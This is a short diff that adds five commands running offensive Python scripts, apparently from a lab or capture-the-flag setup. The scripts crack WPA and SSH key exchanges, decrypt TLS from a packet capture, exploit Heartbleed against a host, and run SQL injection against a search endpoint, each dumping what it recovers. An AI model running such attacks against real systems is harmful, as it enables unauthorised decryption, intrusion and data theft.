@@ -1,0 +1,5 @@
+python3 wpa_crack.py capture.pcap wordlist.txt --dump
+python3 ssh_dh_crack.py capture.pcap --dump
+python3 tls_rsa_decrypt.py capture.pcap --dump
+python3 heartbleed_full.py host 50021 --dump
+python3 sqli_search.py "http://host/search" --dump
